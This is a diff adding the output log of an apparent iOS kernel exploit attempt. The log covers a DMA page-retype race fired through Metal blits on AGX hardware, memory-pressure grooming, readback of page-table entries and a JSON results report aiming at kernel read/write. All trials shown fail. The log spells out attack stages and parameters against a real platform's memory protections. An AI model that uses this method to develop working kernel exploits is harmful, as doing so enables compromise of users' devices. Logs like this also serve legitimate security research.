@@ -1,0 +1,63 @@
+[spby] /bin/sh unavailable (posix_spawn EPERM) — built-in interpreter active
+krwprep — kernel-memory readiness (diagnostic only)
+  target proof: CLOSED until a controlled address change is observed
+  kread backend: NONE
+  kwrite backend: NONE
+race — §4C/§6 campaign on-device (iterations 1, rounds 1, mode pressureios)
+  trace file: /private/var/mobile/Containers/Data/Application/29BDB0A1-FED9-44CF-B2D7-F73193ECDE9D/tmp/race_debug.log
+  fire path: metal-blit-agx — preflight OK (formation pressureios)
+  🧠 exploit core: 1 trials × 1 rounds, variant W, dart-id 0x04, sid 0 (retype page types 11/17/35/37)
+     trigger: metal-blit-agx — hardware_measurement: true
+     formation[0]: ios volatile kr=0 old=0; ios hold=768MB purged=1 churn=16x64 none
+     formation[1]: src-post: intact
+     formation[2]: ios volatile kr=0 old=0; ios hold=1152MB purged=1 churn=16x64 none
+     formation[3]: src-post: intact
+     formation[4]: ios volatile kr=0 old=0; ios hold=1536MB purged=0 churn=16x64 none
+     formation[5]: src-post: intact
+     formation[6]: ios volatile kr=0 old=0; ios hold=1472MB purged=1 churn=16x64 none
+     formation[7]: src-post: intact
+     formation totals: groom 8, decode 0, canary-in-output 0
+     — per-trial log @ delta=0.0 (1 rows) —
+     trial 1: verdict=canary pte_structured=false sleep=3.167000613757409e-06s duration=0.338297665999562s
+     — per-trial log @ delta=0.05 (1 rows) —
+     trial 1: verdict=canary pte_structured=false sleep=0.05606579199957196s duration=0.3022854169994389s
+     — per-trial log @ delta=0.1 (1 rows) —
+     trial 1: verdict=canary pte_structured=false sleep=0.10551116700116836s duration=0.2390600840008119s
+     delta=0.0: hits=0/1 verdicts(canary=1 fault=0 pte=0)
+     delta=0.05: hits=0/1 verdicts(canary=1 fault=0 pte=0)
+     delta=0.1: hits=0/1 verdicts(canary=1 fault=0 pte=0)
+     §4E: no hits yet — write path armed, waiting for pte-structured hit to fire
+  formation[0]: ios volatile kr=0 old=0; ios hold=768MB purged=1 churn=16x64 none
+  formation totals: groom-observed 8/8; readout 0 (decode reused canary buffer 0)
+  §4D wide readback: 0 structured page(s) total; peak 0/1 in one trial
+     §4D pages: canary=1 structured=0 other=0 of 1
+  §4D wide readback: 0 structured page(s) total; peak 0/1 in one trial
+     §4D pages: canary=1 structured=0 other=0 of 1
+  race trace tail (24 lines @ /private/var/mobile/Containers/Data/Application/29BDB0A1-FED9-44CF-B2D7-F73193ECDE9D/tmp/race_debug.log):
+     2026-11-11T03:21:08.978Z diag: lock begin
+     2026-11-11T03:21:08.981Z diag: lock ok
+     2026-11-11T03:21:08.981Z diag: base ok
+     2026-11-11T03:21:08.983Z diag: cmp ok state=intact
+     2026-11-11T03:21:08.983Z diag: unlock ok
+     2026-11-11T03:21:08.986Z fireRead: src-post intact
+     2026-11-11T03:21:08.986Z §4D pages: canary=1 structured=0 other=0 of 1
+     2026-11-11T03:21:08.988Z capture begin mode=pressureios
+     2026-11-11T03:21:08.989Z capture done (prime blit ok)
+     2026-11-11T03:21:08.989Z freeGroom begin
+     2026-11-11T03:21:08.989Z pressureios: volatile set (old=0), climb begin
+     2026-11-11T03:21:09.095Z pressureios: PURGED at 1472MB (state readback=2 empty)
+     2026-11-11T03:21:09.095Z pressureios: climb end held=1472MB purged=1
+     2026-11-11T03:21:09.109Z freeGroom done: ios volatile kr=0 old=0; ios hold=1472MB purged=1 none
+     2026-11-11T03:21:09.216Z fireRead: blit2 begin
+     2026-11-11T03:21:09.218Z fireRead: blit2 ok
+     2026-11-11T03:21:09.219Z fireRead: getBytes ok len=16384
+     2026-11-11T03:21:09.220Z diag: lock begin
+     2026-11-11T03:21:09.221Z diag: lock ok
+     2026-11-11T03:21:09.222Z diag: base ok
+     2026-11-11T03:21:09.223Z diag: cmp ok state=intact
+     2026-11-11T03:21:09.225Z diag: unlock ok
+     2026-11-11T03:21:09.227Z fireRead: src-post intact
+     2026-11-11T03:21:09.228Z §4D pages: canary=1 structured=0 other=0 of 1
+  report json (2580 bytes): {"configuration":{"client":"metal-blit-agx","dart_id":4,"iterations":1,"iterations_per_round":1,"master_seed":539365410,"protect_access_delays":[0,0.050000000000000003,0.10000000000000001],"round_seeds":[3822717352348413688],"rounds":1,"sid":0,"variant":"W"},"experiment":"hardware-sptm-dart-retype-race","hardware_measurement":true,"results":{"delta=0.0":{"hit_rate":0,"hits":0,"iterations":1,"iterations_to_first_hit":null,"observed_pas":[],"pte_verdicts":0,"round_hit_rates":[0],"round_spread":{"max":0,"median":0,"min":0,"population_stdev":0},"verdict_counts":{"canary":1,"fault":0,"pte":0}},"delta=0.1":{"hit_rate":0,"hits":0,"iterations":1,"iterations_to_first_hit":null,"observed_pas":[],"pte_verdicts":0,"round_hit_rates":[0],"round_spread":{"max":0,"median":0,"min":0,"population_stdev":0},"verdict_counts":{"canary":1,"fault":0,"pte":0}},"delta=0.05":{"hit_rate":0,"hits":0,"iterations":1,"iterations_to_first_hit":null,"observed_pas":[],"pte_verdicts":0,"round_hit_rates":[0],"round_spread":{"max":0,"median":0,"min":0,"population_stdev":0},"verdict_counts":{"canary":1,"fault":0,"pte":0}}},"schema_version":2,"security_property":"A page marked protected is unreachable by non-secure DMA, including during retype transitions.","separate_primitive_required":"A valid physical-address\/DART-handle leak and a DMA-capable client are required; this model supplies neither.","synthetic":false,"trials":{"delta=0.0":[{"content_class":"a702e62c0eb432e7","content_len":16384,"delta":0,"note":"","pte_structured":false,"round":1,"sleep_delay":3.1670006137574092e-06,"trial":1,"trial_duration":0.33829766599956201,"trial_in_round":0,"ts_capture":8277.2097093749999,"ts_fire":8277.4925157500002,"ts_groom":8277.4925125829996,"ts_readback":8277.5480070409994,"verdict":"canary"}],"delta=0.1":[{"content_class":"a702e62c0eb432e7","content_len":16384,"delta":0.10000000000000001,"note":"","pte_structured":false,"round":1,"sleep_delay":0.10551116700116836,"trial":1,"trial_duration":0.23906008400081191,"trial_in_round":0,"ts_capture":8277.8621054159994,"ts_fire":8278.0883723330007,"ts_groom":8277.9828611659996,"ts_readback":8278.1011655000002,"verdict":"canary"}],"delta=0.05":[{"content_class":"a702e62c0eb432e7","content_len":16384,"delta":0.050000000000000003,"note":"","pte_structured":false,"round":1,"sleep_delay":0.056065791999571957,"trial":1,"trial_duration":0.30228541699943889,"trial_in_round":0,"ts_capture":8277.5572955410007,"ts_fire":8277.8444062500002,"ts_groom":8277.7883404580007,"ts_readback":8277.8595809580002,"verdict":"canary"}]},"trigger":"metal-blit-agx"}
+  wall: 0.896s
+race verdict: survival or KERN_SUCCESS is not kread/kwrite
